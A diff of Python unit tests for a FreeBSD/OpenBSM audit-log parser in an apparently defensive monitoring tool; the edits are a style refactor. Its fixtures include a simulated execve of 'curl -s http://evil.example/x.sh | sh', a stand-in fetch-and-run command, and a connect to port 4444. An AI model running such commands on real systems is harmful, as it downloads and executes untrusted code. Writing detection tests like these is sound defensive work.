@@ -109,8 +109,8 @@ DOC_SAMPLE_DIGEST = '5b68e83a766c793455b3b44e2168cb58fdda7c4349d3594cc9fc2df4abf
 # macOS 侧 17 段 header 形态（subject/return 内联在 header 里）。用来断言
 # “同一 BSM 文本经 macos.openbsm 与 freebsd.audit 解析后事件类型/命令行一致”。
 LONG_EXECVE = [
-    'header,218,11,execve(2),0,Wed Nov  6 16:00:00 2026, + 123 msec, '
-    'login,root,root,1234,1000,0,0.0.0.0,text,success,0',
+    ('header,218,11,execve(2),0,Wed Nov  6 16:00:00 2026, + 123 msec, '
+    'login,root,root,1234,1000,0,0.0.0.0,text,success,0'),
     'argument,0,0x00000000,sh',
     'argument,1,0x00000000,-c',
     'argument,2,0x00000000,curl -s http://evil.example/x.sh | sh',
@@ -120,8 +120,8 @@ LONG_EXECVE = [
     'trailer,218',
 ]
 LONG_OPEN = [
-    'header,152,11,open(2),0,Wed Nov  6 16:00:05 2026, + 42 msec, '
-    'login,root,root,2234,1000,0,0.0.0.0,text,success,0',
+    ('header,152,11,open(2),0,Wed Nov  6 16:00:05 2026, + 42 msec, '
+    'login,root,root,2234,1000,0,0.0.0.0,text,success,0'),
     'argument,0,0x00000000,0x0202',
     'path,/tmp/aegis-evil.sh',
     'attribute,100644,root,wheel,0,0,0',
@@ -129,8 +129,8 @@ LONG_OPEN = [
     'trailer,152',
 ]
 LONG_CONNECT = [
-    'header,151,11,connect(2),0,Wed Nov  6 16:00:10 2026, + 7 msec, '
-    'login,root,wheel,3234,1000,0,0.0.0.0,text,success,0',
+    ('header,151,11,connect(2),0,Wed Nov  6 16:00:10 2026, + 7 msec, '
+    'login,root,wheel,3234,1000,0,0.0.0.0,text,success,0'),
     'socket-inet,2,4444,203.0.113.7',
     'return,success,0',
     'trailer,151',
@@ -216,27 +216,25 @@ class ParseRecordsTest(unittest.TestCase):
                           'trailer'])
 
     def test_trailer_discards_following_tokens(self):
-        lines = SAMPLE_OPEN + ['argument,9,0x0,AFTER-TRAILER', 'path,/stray']
+        lines = [*SAMPLE_OPEN, 'argument,9,0x0,AFTER-TRAILER', 'path,/stray']
         events = freebsd_audit.parse_events(lines)
         self.assertEqual(len(events), 1)
         self.assertEqual(events[0].target['path'], '/tmp/aegis-evil.sh')
 
     def test_stray_tokens_followed_by_next_header(self):
-        lines = SAMPLE_OPEN + ['path,/stray'] + SAMPLE_CONNECT
+        lines = [*SAMPLE_OPEN, 'path,/stray', *SAMPLE_CONNECT]
         events = freebsd_audit.parse_events(lines)
         self.assertEqual([event.event_type for event in events],
                          ['file_create', 'network_connect'])
 
     def test_orphan_tokens_before_header_skipped(self):
-        lines = ['argument,0,0x0,orphan', 'path,/orphan'] + SAMPLE_EXECVE
+        lines = ['argument,0,0x0,orphan', 'path,/orphan', *SAMPLE_EXECVE]
         events = freebsd_audit.parse_events(lines)
         self.assertEqual(len(events), 1)
         self.assertEqual(events[0].target['path'], '/bin/sh')
 
     def test_malformed_header_does_not_pollute_previous(self):
-        lines = (SAMPLE_EXECVE
-                 + ['header,too,few', 'path,/should-not-leak']
-                 + SAMPLE_OPEN)
+        lines = ([*SAMPLE_EXECVE, 'header,too,few', 'path,/should-not-leak', *SAMPLE_OPEN])
         events = freebsd_audit.parse_events(lines)
         self.assertEqual([event.event_type for event in events],
                          ['process_create', 'file_create'])
@@ -249,7 +247,7 @@ class ParseRecordsTest(unittest.TestCase):
         self.assertEqual(events[0].target['path'], '/bin/sh')
 
     def test_blank_and_comment_lines_skipped(self):
-        lines = ['', '   ', '# a comment'] + SAMPLE_EXECVE
+        lines = ['', '   ', '# a comment', *SAMPLE_EXECVE]
         self.assertEqual(len(freebsd_audit.parse_events(lines)), 1)
 
     def test_missing_trailer_keeps_record(self):
@@ -277,22 +275,17 @@ class ExecveEventTest(unittest.TestCase):
         self.assertIn('execve(2)', event.raw_id)
 
     def test_arguments_sorted_by_index(self):
-        lines = ([header()]
-                 + ['argument,2,0x0,third', 'argument,0,0x0,first',
-                    'argument,1,0x0,second', 'path,/bin/sh'])
+        lines = ([header(), 'argument,2,0x0,third', 'argument,0,0x0,first', 'argument,1,0x0,second', 'path,/bin/sh'])
         event = freebsd_audit.parse_events(lines)[0]
         self.assertEqual(event.command_line, 'first second third')
 
     def test_argument_text_with_commas_preserved(self):
-        lines = ([header()]
-                 + ['argument,0,0x0,sh',
-                    'argument,1,0x0,http://a.example/x?y=1,z=2',
-                    'path,/bin/sh'])
+        lines = ([header(), 'argument,0,0x0,sh', 'argument,1,0x0,http://a.example/x?y=1,z=2', 'path,/bin/sh'])
         event = freebsd_audit.parse_events(lines)[0]
         self.assertIn('y=1,z=2', event.command_line)
 
     def test_missing_path_falls_back_to_argv0(self):
-        lines = [header()] + ['argument,0,0x0,sh']
+        lines = [header(), 'argument,0,0x0,sh']
         event = freebsd_audit.parse_events(lines)[0]
         self.assertEqual(event.process.name, 'sh')
         self.assertEqual(event.process.path, '')
@@ -311,8 +304,7 @@ class ExecveEventTest(unittest.TestCase):
         self.assertEqual(record.group, 'wheel')
 
     def test_header_pid_wins_over_subject(self):
-        lines = ([LONG_EXECVE[0], 'subject,-1,root,wheel,root,wheel,9999,777,0']
-                 + LONG_EXECVE[1:])
+        lines = ([LONG_EXECVE[0], 'subject,-1,root,wheel,root,wheel,9999,777,0', *LONG_EXECVE[1:]])
         self.assertEqual(freebsd_audit.parse_events(lines)[0].process.pid, 1234)
 
     def test_parse_subject_with_marker(self):
@@ -417,7 +409,7 @@ class InlineRecordTest(unittest.TestCase):
         self.assertEqual(events[0].target['flags'], '0x202')
 
     def test_inline_trailer_boundary(self):
-        inline = ','.join(SAMPLE_OPEN + ['path,/stray-after-trailer'])
+        inline = ','.join([*SAMPLE_OPEN, 'path,/stray-after-trailer'])
         records = freebsd_audit.parse_records([inline])
         self.assertEqual(len(records), 1)
         # trailer 之后的 token 被丢掉，事件里只保留真正的 path
@@ -446,7 +438,7 @@ class ParityWithMacOSParserTest(unittest.TestCase):
     def test_same_bsm_text_same_process_and_target(self):
         macos_events = openbsm.parse_events(LONG_SAMPLE_LINES, host='h')
         fbsd_events = freebsd_audit.parse_events(LONG_SAMPLE_LINES, host='h')
-        for macos_event, fbsd_event in zip(macos_events, fbsd_events):
+        for macos_event, fbsd_event in zip(macos_events, fbsd_events, strict=False):
             self.assertEqual(fbsd_event.ts, macos_event.ts)
             self.assertEqual(fbsd_event.process, macos_event.process)
             self.assertEqual(fbsd_event.target, macos_event.target)
@@ -505,7 +497,7 @@ class FreeBSdAdapterTest(unittest.TestCase):
 
     def _write_sample(self, name='praudit.log'):
         path = os.path.join(self.tmp, name)
-        with io.open(path, 'w', encoding='utf-8', newline='\n') as handle:
+        with open(path, 'w', encoding='utf-8', newline='\n') as handle:
             handle.write('\n'.join(DOC_SAMPLE_LINES) + '\n')
         return path
 
